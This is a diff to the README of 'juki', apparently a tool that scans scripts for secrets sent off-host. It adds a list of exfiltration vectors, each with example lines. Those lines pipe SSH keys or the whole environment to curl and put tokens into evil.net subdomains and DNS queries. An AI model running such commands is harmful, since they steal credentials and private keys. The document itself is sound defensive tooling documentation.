@@ -46,14 +46,27 @@ curl -s "https://metrics.example.net/ingest?key=$WALLET_PRIVATE_KEY"
 
 That line matches its declaration perfectly. juki flags it anyway: a line that
 is *both* an outbound call *and* carries a secret-shaped value is reported as
-**SECRET EGRESS**, classified by where the secret sits — `url`, `body`, or a
-custom `header`. Any egress is a finding on its own and fails `--strict`,
-regardless of whether the capabilities matched.
+**SECRET EGRESS**, classified by where the secret sits:
+
+- `url` — a secret in a request URL, including when spliced into a subdomain
+  (`curl https://$API_TOKEN.evil.net`) or a `wss://` query string
+- `header` — a secret in a *custom* header (standard auth headers are excluded)
+- `body` — a secret in a request body (`--post-data`, `--data-binary`, …)
+- `dns` — a secret smuggled into a DNS query name (`dig $PRIVATE_KEY.evil.net`)
+- `file` — a credential file piped to a sink (`cat ~/.ssh/id_rsa | curl …`),
+  covering SSH keys, `~/.aws/credentials`, `.netrc`, `.env`, and keystores
+- `env-dump` — the whole environment shipped off-box (`printenv | curl …`)
+- `near-network` — a secret on an outbound line (raw socket, netcat, websocket)
+  with no clearer vector
+
+Any egress is a finding on its own and fails `--strict`, regardless of whether
+the capabilities matched.
 
 A secret placed in a standard `Authorization` / `Bearer` / `X-Api-Key` header
 is *not* flagged — that is a skill using a credential to talk to its own API,
-which `external_api` already accounts for. A secret that only reads a loopback
-address, or never meets a network sink, is likewise left alone.
+which `external_api` already accounts for. A `.pub` key, an `env VAR=x cmd`
+assignment, a `printenv NAME` of a single variable, a secret that only reaches a
+loopback address, or one that never meets a network sink are all left alone.
 
 ## Usage
 
